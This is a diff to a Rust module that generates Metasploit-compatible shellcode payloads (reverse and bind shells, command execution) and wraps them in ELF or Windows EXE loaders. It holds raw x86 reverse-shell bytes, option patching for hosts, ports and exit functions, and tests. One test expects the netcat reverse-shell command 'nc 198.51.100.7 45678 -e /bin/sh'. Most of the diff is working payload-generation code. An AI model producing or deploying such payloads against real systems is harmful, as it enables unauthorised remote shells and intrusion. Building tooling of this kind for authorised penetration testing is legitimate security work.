@@ -1,31 +1,22 @@
 //! Native Metasploit-compatible payload generation and reverse handler.
 //!
-//! Payload byte templates are ported verbatim from rapid7/metasploit-framework
-//! `modules/payloads/singles/...` (BSD-3-Clause, see `LICENSE.msf`); the ELF
-//! loader templates come from `data/templates/`. Everything else (patching,
-//! output formats, handler) is Rust. No Ruby, no Metasploit install, no
-//! subprocess.
+//! Payload byte templates and option layouts are ported from
+//! rapid7/metasploit-framework `modules/payloads/singles/...` (BSD-3-Clause,
+//! see `LICENSE.msf`) and `data/templates/`. The generated catalog covers all
+//! 325 upstream single payloads: supported entries reproduce Metasploit 6.5.9
+//! byte-for-byte against the 5-vector oracle in `tests/vectors.json`,
+//! unsupported entries carry an explicit reason. No Ruby, no Metasploit
+//! install, no subprocess.
 
-mod payloads;
+mod catalog;
 
-use anyhow::{bail, Context, Result};
+use anyhow::{anyhow, bail, Context, Result};
 use base64::Engine as _;
+use catalog::{Append, ElfTpl, Entry, Field, Kind};
 use std::fmt::Write as _;
 use std::io::{self, Read, Write};
-use std::net::{IpAddr, Shutdown, TcpListener, TcpStream};
+use std::net::{IpAddr, Ipv4Addr, Ipv6Addr, Shutdown, TcpListener, TcpStream};
 use std::time::Duration;
-
-/// Supported Metasploit payload names.
-pub const PAYLOADS: &[&str] = &[
-    "linux/x64/shell_reverse_tcp",
-    "linux/x64/shell_bind_tcp",
-    "linux/x86/shell_reverse_tcp",
-    "linux/x86/shell_bind_tcp",
-    "windows/x64/shell_reverse_tcp",
-    "windows/x64/shell_bind_tcp",
-    "windows/shell_reverse_tcp",
-    "windows/shell_bind_tcp",
-];
 
 /// Default payload for `redhawk msfvenom` when `-p` is omitted.
 pub const DEFAULT_PAYLOAD: &str = "windows/x64/shell_reverse_tcp";
@@ -46,8 +37,68 @@ pub enum Output {
     Text(String),
 }
 
+/// Per-payload options. `None` fields fall back to the upstream module
+/// default recorded in the catalog (`TAG`, `SCOPEID`, `SHELL`, `ARGV0`).
+#[derive(Clone, Debug, Default)]
+pub struct Options {
+    pub lhost: String,
+    pub lport: u16,
+    pub rhost: Option<String>,
+    pub ahost: Option<String>,
+    pub cport: Option<u16>,
+    pub cmd: Option<String>,
+    pub exitfunc: Option<String>,
+    pub tag: Option<String>,
+    pub shell: Option<String>,
+    pub argv0: Option<String>,
+    pub dll: Option<String>,
+    pub scopeid: Option<u32>,
+    pub shellpath: Option<String>,
+}
+
+/// Catalog listing for CLI help / `msfvenom --list`.
+pub struct PayloadInfo {
+    pub name: &'static str,
+    pub display: &'static str,
+    pub arch: &'static str,
+    pub platform: &'static str,
+    pub supported: bool,
+    pub reason: &'static str,
+}
+
+pub fn payloads() -> impl Iterator<Item = PayloadInfo> {
+    catalog::ENTRIES.iter().map(|e| PayloadInfo {
+        name: e.name,
+        display: e.display,
+        arch: e.arch,
+        platform: e.platform,
+        supported: e.kind != Kind::Unsupported,
+        reason: e.reason,
+    })
+}
+
+fn raw_entry(name: &str) -> Option<&'static Entry> {
+    catalog::ENTRIES.iter().copied().find(|e| e.name == name)
+}
+
+fn lookup(name: &str) -> Result<&'static Entry> {
+    let e = raw_entry(name)
+        .ok_or_else(|| anyhow!("unknown payload: {name}\nsee `redhawk msfvenom --list`"))?;
+    if e.kind == Kind::Unsupported {
+        bail!(
+            "unsupported payload: {name}: {}\nsee `redhawk msfvenom --list`",
+            e.reason
+        );
+    }
+    Ok(e)
+}
+
+pub fn is_supported(name: &str) -> bool {
+    raw_entry(name).is_some_and(|e| e.kind != Kind::Unsupported)
+}
+
 pub fn is_bind(name: &str) -> bool {
-    name.contains("bind_tcp")
+    name.contains("bind")
 }
 
 pub fn is_windows(name: &str) -> bool {
@@ -55,70 +106,337 @@ pub fn is_windows(name: &str) -> bool {
 }
 
 pub fn default_format(name: &str) -> &'static str {
-    if name.starts_with("windows/x64/") {
-        "exe"
-    } else if is_windows(name) {
-        // 32-bit Windows has no embedded loader stub yet.
-        "raw"
+    raw_entry(name).map_or("raw", |e| e.default_fmt)
+}
+
+fn text_has(tpl: &[u8], marker: &[u8]) -> bool {
+    tpl.windows(marker.len()).any(|w| w == marker)
+}
+
+fn marker(e: &Entry, key: &str) -> bool {
+    let mut m = Vec::with_capacity(key.len() + 2);
+    m.push(0x1f);
+    m.extend_from_slice(key.as_bytes());
+    m.push(0x1f);
+    e.kind == Kind::Text && text_has(e.template, &m)
+}
+
+fn field_used(e: &Entry, field: Field, marker_key: &str) -> bool {
+    e.patches.iter().any(|p| p.field == field) || marker(e, marker_key)
+}
+
+fn uses_lport(e: &Entry) -> bool {
+    field_used(e, Field::LPort, "LPORT")
+}
+
+fn uses_cport(e: &Entry) -> bool {
+    field_used(e, Field::CPort, "CPORT")
+}
+
+fn uses_cmd(e: &Entry) -> bool {
+    e.kind == Kind::Builtin || e.append == Append::Cmd || marker(e, "CMD")
+}
+
+fn entry_requires_port(e: &Entry) -> bool {
+    if e.kind == Kind::Builtin {
+        return true;
+    }
+    uses_lport(e) || (uses_cport(e) && e.cport_default == 0)
+}
+
+fn entry_has_host_field(e: &Entry) -> bool {
+    e.kind == Kind::Builtin
+        || field_used(e, Field::LHost, "LHOST")
+        || field_used(e, Field::RHost, "RHOST")
+        || field_used(e, Field::AHost, "AHOST")
+}
+
+/// LHost is required; RHost (a bind address) is optional and defaults to
+/// 0.0.0.0; AHost is a required allow-list address.
+fn entry_requires_host(e: &Entry) -> bool {
+    e.kind == Kind::Builtin
+        || field_used(e, Field::LHost, "LHOST")
+        || field_used(e, Field::AHost, "AHOST")
+}
+
+/// Validate that every explicitly supplied optional field is actually read by
+/// the payload, so a CLI flag is never silently ignored.
+fn validate_options(entry: &Entry, o: &Options) -> Result<()> {
+    let checks: [(&str, bool, bool); 11] = [
+        ("RHOST", o.rhost.is_some(), field_used(entry, Field::RHost, "RHOST")),
+        ("AHOST", o.ahost.is_some(), field_used(entry, Field::AHost, "AHOST")),
+        ("CPORT", o.cport.is_some(), uses_cport(entry)),
+        ("CMD", o.cmd.is_some(), uses_cmd(entry)),
+        (
+            "EXITFUNC",
+            o.exitfunc.is_some(),
+            field_used(entry, Field::ExitNew, "EXITFUNC")
+                || field_used(entry, Field::ExitXpfw, "EXITFUNC"),
+        ),
+        ("TAG", o.tag.is_some(), field_used(entry, Field::Tag, "TAG")),
+        ("SHELL", o.shell.is_some(), field_used(entry, Field::Shell, "SHELL")),
+        ("ARGV0", o.argv0.is_some(), field_used(entry, Field::Argv0, "ARGV0")),
+        ("SCOPEID", o.scopeid.is_some(), field_used(entry, Field::ScopeId, "SCOPEID")),
+        ("DLL", o.dll.is_some(), entry.append == Append::Dll),
+        ("SHELLPATH", o.shellpath.is_some(), marker(entry, "ShellPath")),
+    ];
+    for (name, given, used) in checks {
+        if given && !used {
+            bail!("{name} is not used by payload {}", entry.name);
+        }
+    }
+    Ok(())
+}
+
+/// True when the payload needs LHOST/AHOST supplied (RHost is optional).
+pub fn requires_host(name: &str) -> bool {
+    raw_entry(name).is_some_and(entry_requires_host)
+}
+
+/// True when the payload needs a port supplied (CPORT-only payloads with a
+/// built-in default do not).
+pub fn requires_port(name: &str) -> bool {
+    raw_entry(name).is_some_and(entry_requires_port)
+}
+
+/// True when the payload reads any host field (-l/--rhost/--ahost accepted).
+pub fn accepts_host(name: &str) -> bool {
+    raw_entry(name).is_some_and(entry_has_host_field)
+}
+
+/// True when the payload reads LPORT or CPORT (-P/--cport accepted).
+pub fn accepts_port(name: &str) -> bool {
+    raw_entry(name).is_some_and(|e| {
+        e.kind == Kind::Builtin || uses_lport(e) || uses_cport(e)
+    })
+}
+
+/// Verify the payload exists and is supported before target parsing.
+pub fn check(name: &str) -> Result<()> {
+    lookup(name).map(|_| ())
+}
+
+fn host_need(entry: &Entry, field: Field) -> usize {
+    let mut need: usize = 0;
+    for p in entry.patches {
+        if p.field == field {
+            need = need.max(p.start as usize + p.len as usize);
+        }
+    }
+    if need > 4 {
+        16
     } else {
-        "elf"
+        4
     }
 }
 
-fn check_payload(name: &str) -> Result<()> {
-    if PAYLOADS.contains(&name) {
-        return Ok(());
+fn host_bytes(spec: &str, want_v6: bool, what: &str) -> Result<Vec<u8>> {
+    let ip: IpAddr = spec
+        .trim()
+        .parse()
+        .map_err(|_| anyhow!("{what} must be an IP address, got {spec:?}"))?;
+    match (ip, want_v6) {
+        (IpAddr::V4(v), false) => Ok(v.octets().to_vec()),
+        (IpAddr::V6(v), true) => Ok(v.octets().to_vec()),
+        // Upstream Payload#substitute_vars maps IPv4 to fe80::5efe:a.b.c.d
+        // for ADDR6 offsets.
+        (IpAddr::V4(v), true) => {
+            let o = v.octets();
+            let mapped: Ipv6Addr = format!("fe80::5efe:{}.{}.{}.{}", o[0], o[1], o[2], o[3])
+                .parse()
+                .map_err(|_| anyhow!("{what}: IPv4-to-IPv6 mapping failed"))?;
+            Ok(mapped.octets().to_vec())
+        }
+        (IpAddr::V6(_), false) => {
+            bail!("{what} must be an IPv4 address for this payload, got {spec:?}")
+        }
     }
-    bail!(
-        "unsupported payload: {name}\nsupported: {}",
-        PAYLOADS.join(", ")
-    )
 }
 
-fn parse_ipv4(host: &str) -> Result<[u8; 4]> {
-    let host = host.trim();
-    let parts: Vec<&str> = host.split('.').collect();
-    if parts.len() != 4 {
-        bail!("lhost must be an IPv4 address for shell payloads: {host:?}");
+fn exit_hash(xpfw: bool, exitfunc: Option<&str>) -> Result<u32> {
+    let name = exitfunc.unwrap_or("process");
+    let table: [(&str, u32); 4] = if xpfw {
+        [
+            ("process", 0x73e2_d87e),
+            ("thread", 0x60e0_ceef),
+            ("seh", 0x5f04_8af0),
+            ("none", 0xf8e8_d42e),
+        ]
+    } else {
+        [
+            ("process", 0x689f_64cd),
+            ("thread", 0xf031_db9b),
+            ("seh", 0x1d39_9cd0),
+            ("none", 0xf8e8_d42e),
+        ]
+    };
+    table
+        .iter()
+        .find(|(k, _)| *k == name)
+        .map(|(_, v)| *v)
+        .ok_or_else(|| anyhow!("EXITFUNC must be process, thread, seh or none, got {name:?}"))
+}
+
+fn host_field(entry: &Entry, o: &Options, field: Field) -> Result<Vec<u8>> {
+    let (raw, what) = match field {
+        Field::LHost => (o.lhost.as_str(), "lhost"),
+        Field::RHost => (o.rhost.as_deref().unwrap_or(&o.lhost), "rhost"),
+        Field::AHost => (
+            o.ahost
+                .as_deref()
+                .or(o.rhost.as_deref())
+                .unwrap_or(&o.lhost),
+            "ahost",
+        ),
+        _ => unreachable!(),
+    };
+    host_bytes(raw, host_need(entry, field) > 4, what)
+}
+
+fn padded_field(s: &str, what: &str) -> Result<Vec<u8>> {
+    if s.len() >= 16 {
+        bail!("{what} must be under 16 bytes, got {}", s.len());
     }
-    let mut out = [0u8; 4];
-    for (i, p) in parts.iter().enumerate() {
-        out[i] = p
-            .parse::<u8>()
-            .map_err(|_| anyhow::anyhow!("invalid IPv4 address: {host:?}"))?;
+    let mut out = vec![0u8; 16];
+    out[..s.len()].copy_from_slice(s.as_bytes());
+    Ok(out)
+}
+
+fn field_data(entry: &Entry, o: &Options, field: Field) -> Result<Vec<u8>> {
+    Ok(match field {
+        Field::LHost | Field::RHost | Field::AHost => host_field(entry, o, field)?,
+        Field::LPort => o.lport.to_be_bytes().to_vec(),
+        Field::CPort => o
+            .cport
+            .or(if o.lport != 0 { Some(o.lport) } else { None })
+            .unwrap_or(entry.cport_default)
+            .to_be_bytes()
+            .to_vec(),
+        Field::ExitNew => exit_hash(false, o.exitfunc.as_deref())?.to_le_bytes().to_vec(),
+        Field::ExitXpfw => exit_hash(true, o.exitfunc.as_deref())?.to_le_bytes().to_vec(),
+        Field::Tag => o
+            .tag
+            .as_deref()
+            .unwrap_or(entry.tag_default)
+            .as_bytes()
+            .to_vec(),
+        Field::ScopeId => o
+            .scopeid
+            .unwrap_or(entry.scopeid_default)
+            .to_le_bytes()
+            .to_vec(),
+        Field::Shell => padded_field(o.shell.as_deref().unwrap_or("/bin/sh"), "SHELL")?,
+        Field::Argv0 => padded_field(o.argv0.as_deref().unwrap_or("sh"), "ARGV0")?,
+    })
+}
+
+fn resolve_binary(entry: &Entry, o: &Options) -> Result<Vec<u8>> {
+    let mut buf = entry.template.to_vec();
+    for p in entry.patches {
+        let data = field_data(entry, o, p.field)?;
+        let start = p.start as usize;
+        let len = p.len as usize;
+        if p.field == Field::Tag && data.len() != len {
+            bail!(
+                "TAG for {} must be exactly {len} bytes, got {}",
+                entry.name,
+                data.len()
+            );
+        }
+        if start + len > data.len() {
+            bail!("internal catalog error: short field for {}", entry.name);
+        }
+        let mut chunk = data[start..start + len].to_vec();
+        if p.rev {
+            chunk.reverse();
+        }
+        let off = p.off as usize;
+        if off + len > buf.len() {
+            bail!("internal catalog error: patch out of range for {}", entry.name);
+        }
+        buf[off..off + len].copy_from_slice(&chunk);
+    }
+    match entry.append {
+        Append::None => {}
+        Append::Cmd => {
+            let cmd = o.cmd.as_deref().unwrap_or(entry.cmd_default);
+            buf.extend_from_slice(cmd.as_bytes());
+            buf.push(0);
+        }
+        Append::Dll => {
+            let dll = o
+                .dll
+                .as_deref()
+                .ok_or_else(|| anyhow!("DLL=<path> is required for {}", entry.name))?;
+            buf.extend_from_slice(dll.as_bytes());
+            buf.push(0);
+        }
+    }
+    Ok(buf)
+}
+
+/// Text payloads store `\x1fOPTION\x1f` markers in their upstream template.
+fn resolve_text(entry: &Entry, o: &Options) -> Result<Vec<u8>> {
+    let tpl = entry.template;
+    let mut out = Vec::with_capacity(tpl.len() + 64);
+    let mut i = 0;
+    while i < tpl.len() {
+        if tpl[i] == 0x1f {
+            if let Some(rel) = tpl[i + 1..].iter().position(|&b| b == 0x1f) {
+                let name = &tpl[i + 1..i + 1 + rel];
+                let val = match name {
+                    b"LHOST" => o.lhost.clone(),
+                    b"RHOST" => o.rhost.clone().unwrap_or_else(|| o.lhost.clone()),
+                    b"AHOST" => o
+                        .ahost
+                        .clone()
+                        .or_else(|| o.rhost.clone())
+                        .unwrap_or_else(|| o.lhost.clone()),
+                    b"LPORT" => o.lport.to_string(),
+                    b"CPORT" => o.cport.unwrap_or(o.lport).to_string(),
+                    b"CMD" => o
+                        .cmd
+                        .clone()
+                        .unwrap_or_else(|| entry.cmd_default.to_string()),
+                    b"ShellPath" => o
+                        .shellpath
+                        .clone()
+                        .unwrap_or_else(|| entry.shellpath_default.to_string()),
+                    other => bail!(
+                        "unknown template option {} in {}",
+                        String::from_utf8_lossy(other),
+                        entry.name
+                    ),
+                };
+                out.extend_from_slice(val.as_bytes());
+                i += rel + 2;
+                continue;
+            }
+        }
+        out.push(tpl[i]);
+        i += 1;
     }
     Ok(out)
 }
 
-fn write_port(buf: &mut [u8], off: usize, port: u16) {
-    buf[off..off + 2].copy_from_slice(&port.to_be_bytes());
-}
-
-fn write_host(buf: &mut [u8], off: usize, ip: [u8; 4]) {
-    buf[off..off + 4].copy_from_slice(&ip);
-}
-
-/// Linux x86 reverse_tcp is generated (not a fixed template) by upstream's
-/// `generate` method: socket/dup2/connect, then `push` the padded `/bin/sh`
-/// path and `execve`.
-fn linux_x86_reverse_tcp(ip: [u8; 4], port: u16) -> Vec<u8> {
+/// Linux x86 reverse_tcp is generated, not a fixed template: socket/dup2/
+/// connect, then `push` the padded CMD bytes and `execve`.
+fn linux_x86_reverse_tcp(ip: Ipv4Addr, port: u16, shell: &str) -> Vec<u8> {
     let mut out = vec![
         0x31, 0xdb, 0xf7, 0xe3, 0x53, 0x43, 0x53, 0x6a, 0x02, 0x89, 0xe1, 0xb0, 0x66, 0xcd, 0x80,
         0x93, 0x59, 0xb0, 0x3f, 0xcd, 0x80, 0x49, 0x79, 0xf9,
     ];
     out.push(0x68);
-    out.extend_from_slice(&ip);
+    out.extend_from_slice(&ip.octets());
     out.extend_from_slice(&[0x68, 0x02, 0x00]);
     out.extend_from_slice(&port.to_be_bytes());
     out.extend_from_slice(&[
         0x89, 0xe1, 0xb0, 0x66, 0x50, 0x51, 0x53, 0xb3, 0x03, 0x89, 0xe1, 0xcd, 0x80, 0x52,
     ]);
-    let shell = b"/bin/sh";
     let rem = shell.len() % 4;
-    let pad = 4 - if rem == 0 { 4 } else { rem };
-    let mut padded = vec![b'/'; pad];
-    padded.extend_from_slice(shell);
-    for chunk in padded.chunks(4).rev() {
+    let pad = if rem == 0 { 0 } else { 4 - rem };
+    let padded = format!("{}{shell}", "/".repeat(pad));
+    for chunk in padded.as_bytes().chunks(4).rev() {
         out.push(0x68);
         out.extend_from_slice(chunk);
     }
@@ -128,62 +446,61 @@ fn linux_x86_reverse_tcp(ip: [u8; 4], port: u16) -> Vec<u8> {
     out
 }
 
-/// Raw shellcode for a Metasploit payload name, with LHOST/LPORT patched in.
-pub fn shellcode(name: &str, lhost: &str, lport: u16) -> Result<Vec<u8>> {
-    check_payload(name)?;
-    if lport == 0 {
+fn resolve_shellcode(entry: &Entry, o: &Options) -> Result<Vec<u8>> {
+    validate_options(entry, o)?;
+    if uses_cmd(entry) && o.cmd.is_none() && entry.cmd_default.is_empty() {
+        bail!("--cmd <command> is required for {}", entry.name);
+    }
+    if entry_requires_port(entry) && o.lport == 0 {
         bail!("lport must be 1-65535");
     }
-    let bind = is_bind(name);
-    let ip = if bind {
-        [0, 0, 0, 0]
-    } else {
-        parse_ipv4(lhost)?
-    };
-    let mut buf: Vec<u8> = match name {
-        "linux/x64/shell_reverse_tcp" => payloads::LINUX_X64_REVERSE_TCP.to_vec(),
-        "linux/x64/shell_bind_tcp" => payloads::LINUX_X64_BIND_TCP.to_vec(),
-        "linux/x86/shell_bind_tcp" => payloads::LINUX_X86_BIND_TCP.to_vec(),
-        "windows/x64/shell_reverse_tcp" => payloads::WINDOWS_X64_REVERSE_TCP.to_vec(),
-        "windows/x64/shell_bind_tcp" => payloads::WINDOWS_X64_BIND_TCP.to_vec(),
-        "windows/shell_reverse_tcp" => payloads::WINDOWS_X86_REVERSE_TCP.to_vec(),
-        "windows/shell_bind_tcp" => payloads::WINDOWS_X86_BIND_TCP.to_vec(),
-        "linux/x86/shell_reverse_tcp" => return Ok(linux_x86_reverse_tcp(ip, lport)),
-        _ => unreachable!(),
-    };
-    let (port_off, host_off) = match name {
-        "linux/x64/shell_reverse_tcp" => (18, Some(20)),
-        "linux/x64/shell_bind_tcp" => (20, None),
-        "linux/x86/shell_bind_tcp" => (21, None),
-        "windows/x64/shell_reverse_tcp" => (232, Some(234)),
-        "windows/x64/shell_bind_tcp" => (232, None),
-        "windows/shell_reverse_tcp" => (197, Some(190)),
-        "windows/shell_bind_tcp" => (192, None),
-        _ => unreachable!(),
-    };
-    write_port(&mut buf, port_off, lport);
-    if let Some(off) = host_off {
-        write_host(&mut buf, off, ip);
+    match entry.kind {
+        Kind::Offset | Kind::Fixed => resolve_binary(entry, o),
+        Kind::Text => resolve_text(entry, o),
+        Kind::Builtin => {
+            let ip: Ipv4Addr = o
+                .lhost
+                .trim()
+                .parse()
+                .map_err(|_| anyhow!("lhost must be an IPv4 address for {}, got {:?}", entry.name, o.lhost))?;
+            Ok(linux_x86_reverse_tcp(
+                ip,
+                o.lport,
+                o.cmd.as_deref().unwrap_or(entry.cmd_default),
+            ))
+        }
+        Kind::Unsupported => unreachable!(),
     }
-    // Upstream's default EXITFUNC=process patches ExitProcess's API hash
-    // (legacy ror13 scheme the templates resolve with) over the template's
-    // ExitThread hash.
-    let exit_off = match name {
-        "windows/x64/shell_reverse_tcp" => Some(422),
-        "windows/x64/shell_bind_tcp" => Some(467),
-        "windows/shell_reverse_tcp" => Some(294),
-        "windows/shell_bind_tcp" => Some(298),
-        _ => None,
-    };
-    if let Some(off) = exit_off {
-        buf[off..off + 4].copy_from_slice(&0x56a2_b5f0u32.to_le_bytes());
-    }
-    Ok(buf)
+}
+
+/// Raw shellcode for a Metasploit payload name, with LHOST/LPORT patched in.
+pub fn shellcode(name: &str, lhost: &str, lport: u16) -> Result<Vec<u8>> {
+    shellcode_with(
+        name,
+        &Options {
+            lhost: lhost.to_string(),
+            lport,
+            ..Options::default()
+        },
+    )
+}
+
+/// Raw shellcode with explicit payload options.
+pub fn shellcode_with(name: &str, opts: &Options) -> Result<Vec<u8>> {
+    let entry = lookup(name)?;
+    resolve_shellcode(entry, opts)
 }
 
 /// Wrap shellcode in an ELF executable using upstream's loader templates.
-fn wrap_elf(sc: &[u8], name: &str) -> Result<Vec<u8>> {
-    let x64 = name.starts_with("linux/x64/");
+fn wrap_elf(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
+    let x64 = match entry.elf_tpl {
+        ElfTpl::X64 => true,
+        ElfTpl::X86 => false,
+        ElfTpl::None => bail!(
+            "elf output requires a linux/x64 or linux/x86 payload, got {}",
+            entry.name
+        ),
+    };
     let tpl = if x64 { TPL_ELF_X64 } else { TPL_ELF_X86 };
     let total = tpl.len() + sc.len();
     let mut out = tpl.to_vec();
@@ -203,9 +520,12 @@ fn wrap_elf(sc: &[u8], name: &str) -> Result<Vec<u8>> {
 
 /// Wrap x64 Windows shellcode in the embedded loader stub: overwrite the
 /// 8 KiB NOP slot (prefixed by STUB_MARKER) in place.
-fn wrap_exe(sc: &[u8], name: &str) -> Result<Vec<u8>> {
-    if !name.starts_with("windows/x64/") {
-        bail!("exe output supports windows/x64 payloads only; use raw or c for 32-bit");
+fn wrap_exe(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
+    if !entry.name.starts_with("windows/x64/") {
+        bail!(
+            "exe output supports windows/x64 payloads only, got {}; use raw or c for other payloads",
+            entry.name
+        );
     }
     if sc.len() > STUB_SLOT {
         bail!("payload too large for exe stub ({} > {STUB_SLOT})", sc.len());
@@ -255,24 +575,34 @@ fn text_format(sc: &[u8], format: &str) -> Result<String> {
     })
 }
 
-/// Build the payload in the requested format (default: exe for Windows, elf
-/// for Linux).
+/// Build the payload in the requested format (default from the catalog: exe
+/// for windows/x64, elf for linux/x64 and linux/x86, raw otherwise).
 pub fn build(name: &str, lhost: &str, lport: u16, format: Option<&str>) -> Result<Output> {
-    check_payload(name)?;
-    let format = format.unwrap_or_else(|| default_format(name)).to_ascii_lowercase();
+    build_with(
+        name,
+        &Options {
+            lhost: lhost.to_string(),
+            lport,
+            ..Options::default()
+        },
+        format,
+    )
+}
+
+/// Build the payload with explicit options.
+pub fn build_with(name: &str, opts: &Options, format: Option<&str>) -> Result<Output> {
+    let entry = lookup(name)?;
+    let format = format
+        .unwrap_or(entry.default_fmt)
+        .to_ascii_lowercase();
     if !FORMATS.contains(&format.as_str()) {
         bail!("unknown format: {format}\nformats: {}", FORMATS.join(", "));
     }
-    let sc = shellcode(name, lhost, lport)?;
+    let sc = resolve_shellcode(entry, opts)?;
     Ok(match format.as_str() {
         "raw" => Output::Binary(sc),
-        "elf" => {
-            if is_windows(name) {
-                bail!("elf output requires a linux payload, got {name}");
-            }
-            Output::Binary(wrap_elf(&sc, name)?)
-        }
-        "exe" => Output::Binary(wrap_exe(&sc, name)?),
+        "elf" => Output::Binary(wrap_elf(&sc, entry)?),
+        "exe" => Output::Binary(wrap_exe(&sc, entry)?),
         other => Output::Text(text_format(&sc, other)?),
     })
 }
@@ -394,16 +724,16 @@ mod tests {
         assert_eq!(sc.len(), 460);
         assert_eq!(&sc[232..234], &4444u16.to_be_bytes());
         assert_eq!(&sc[234..238], &[192, 168, 1, 9]);
-        assert_eq!(&sc[422..426], &[0xf0, 0xb5, 0xa2, 0x56]); // EXITFUNC=process
+        assert_eq!(&sc[422..426], &0x689f_64cdu32.to_le_bytes()); // EXITFUNC=process
         let sc = shellcode("windows/shell_reverse_tcp", "192.168.1.9", 4444).unwrap();
         assert_eq!(sc.len(), 324);
         assert_eq!(&sc[197..199], &4444u16.to_be_bytes());
         assert_eq!(&sc[190..194], &[192, 168, 1, 9]);
-        assert_eq!(&sc[294..298], &[0xf0, 0xb5, 0xa2, 0x56]);
+        assert_eq!(&sc[294..298], &0x689f_64cdu32.to_le_bytes());
     }
 
     #[test]
-    fn patches_bind_ports() {
+    fn patches_bind_ports_and_exitfunc() {
         for (name, off, len, exit) in [
             ("linux/x64/shell_bind_tcp", 20, 86, 0),
             ("linux/x86/shell_bind_tcp", 21, 78, 0),
@@ -414,9 +744,202 @@ mod tests {
             assert_eq!(sc.len(), len, "{name}");
             assert_eq!(&sc[off..off + 2], &31337u16.to_be_bytes(), "{name}");
             if exit > 0 {
-                assert_eq!(&sc[exit..exit + 4], &[0xf0, 0xb5, 0xa2, 0x56], "{name}");
+                assert_eq!(&sc[exit..exit + 4], &0x689f_64cdu32.to_le_bytes(), "{name}");
             }
         }
+    }
+
+    #[test]
+    fn exitfunc_variants_match_oracle_hashes() {
+        for (name, xpfw) in [
+            ("windows/shell_reverse_tcp", false),
+            ("windows/shell_bind_tcp_xpfw", true),
+        ] {
+            for (func, hash) in [
+                ("process", if xpfw { 0x73e2_d87eu32 } else { 0x689f_64cdu32 }),
+                ("thread", if xpfw { 0x60e0_ceef } else { 0xf031_db9bu32 }),
+                ("seh", if xpfw { 0x5f04_8af0 } else { 0x1d39_9cd0u32 }),
+                ("none", 0xf8e8_d42eu32),
+            ] {
+                let sc = shellcode_with(
+                    name,
+                    &Options {
+                        lhost: "127.0.0.1".into(),
+                        lport: 4444,
+                        exitfunc: Some(func.into()),
+                        ..Options::default()
+                    },
+                )
+                .unwrap();
+                let off = if xpfw { 517 } else { 294 };
+                assert_eq!(&sc[off..off + 4], &hash.to_le_bytes(), "{name} {func}");
+            }
+        }
+        let bad = shellcode_with(
+            "windows/shell_reverse_tcp",
+            &Options {
+                lhost: "127.0.0.1".into(),
+                lport: 4444,
+                exitfunc: Some("bogus".into()),
+                ..Options::default()
+            },
+        );
+        assert!(bad.is_err());
+    }
+
+    #[test]
+    fn catalog_options_defaults_and_validation() {
+        // CPORT-only payloads need no port and fall back to the module default.
+        let sc = shellcode_with(
+            "linux/x64/shell_find_port",
+            &Options::default(),
+        )
+        .unwrap();
+        assert_eq!(&sc[39..41], &36247u16.to_be_bytes());
+        let sc = shellcode_with(
+            "linux/x64/shell_find_port",
+            &Options {
+                lport: 1234,
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert_eq!(&sc[39..41], &1234u16.to_be_bytes());
+        let sc = shellcode_with(
+            "linux/x64/shell_find_port",
+            &Options {
+                cport: Some(2345),
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert_eq!(&sc[39..41], &2345u16.to_be_bytes());
+
+        // SCOPEID defaults to 0; the oracle vectors override it to 7.
+        let sc = shellcode_with(
+            "linux/x64/shell_reverse_ipv6_tcp",
+            &Options {
+                lhost: "2001:db8::7".into(),
+                lport: 4444,
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert_eq!(&sc[86..90], &0u32.to_le_bytes());
+        let sc = shellcode_with(
+            "linux/x64/shell_reverse_ipv6_tcp",
+            &Options {
+                lhost: "2001:db8::7".into(),
+                lport: 4444,
+                scopeid: Some(7),
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert_eq!(&sc[86..90], &7u32.to_le_bytes());
+
+        // SHELL / ARGV0 slots are 16-byte zero-padded fields.
+        let sc = shellcode_with(
+            "linux/armle/shell_reverse_tcp",
+            &Options {
+                lhost: "10.0.0.5".into(),
+                lport: 4444,
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert_eq!(&sc[140..148], b"/bin/sh\0");
+        assert_eq!(&sc[156..159], b"sh\0");
+        let sc = shellcode_with(
+            "linux/armle/shell_reverse_tcp",
+            &Options {
+                lhost: "10.0.0.5".into(),
+                lport: 4444,
+                shell: Some("/bin/bash".into()),
+                argv0: Some("busybox".into()),
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert_eq!(&sc[140..150], b"/bin/bash\0");
+        assert_eq!(&sc[156..164], b"busybox\0");
+        let too_long = shellcode_with(
+            "linux/armle/shell_reverse_tcp",
+            &Options {
+                lhost: "10.0.0.5".into(),
+                lport: 4444,
+                shell: Some("x".repeat(16)),
+                ..Options::default()
+            },
+        );
+        assert!(too_long.is_err());
+
+        // Text ShellPath defaults to upstream's /bin/sh.
+        let sc = shellcode_with(
+            "cmd/unix/reverse_netcat_gaping",
+            &Options {
+                lhost: "198.51.100.7".into(),
+                lport: 45678,
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert_eq!(sc, b"nc 198.51.100.7 45678 -e /bin/sh");
+        let sc = shellcode_with(
+            "cmd/unix/reverse_netcat_gaping",
+            &Options {
+                lhost: "198.51.100.7".into(),
+                lport: 45678,
+                shellpath: Some("sh".into()),
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert_eq!(sc, b"nc 198.51.100.7 45678 -e sh");
+
+        // CMD is required when the module has no default, appended otherwise.
+        assert!(shellcode_with("windows/x64/exec", &Options::default()).is_err());
+        let sc = shellcode_with(
+            "windows/x64/exec",
+            &Options {
+                cmd: Some("calc.exe".into()),
+                ..Options::default()
+            },
+        )
+        .unwrap();
+        assert!(sc.ends_with(b"calc.exe\0"));
+        assert!(shellcode_with("cmd/unix/generic", &Options::default()).is_err());
+        assert_eq!(
+            shellcode_with(
+                "cmd/unix/generic",
+                &Options {
+                    cmd: Some("id".into()),
+                    ..Options::default()
+                }
+            )
+            .unwrap(),
+            b"id"
+        );
+
+        // Options the payload does not read are rejected, never ignored.
+        let unused = shellcode_with(
+            "windows/x64/shell_reverse_tcp",
+            &Options {
+                lhost: "127.0.0.1".into(),
+                lport: 4444,
+                tag: Some("TAG".into()),
+                ..Options::default()
+            },
+        );
+        assert!(unused.is_err());
+        assert!(shellcode_with(
+            "osx/x64/shell_find_tag",
+            &Options {
+                cmd: Some("id".into()),
+                ..Options::default()
+            }
+        )
+        .is_err());
     }
 
     #[test]
@@ -447,6 +970,18 @@ mod tests {
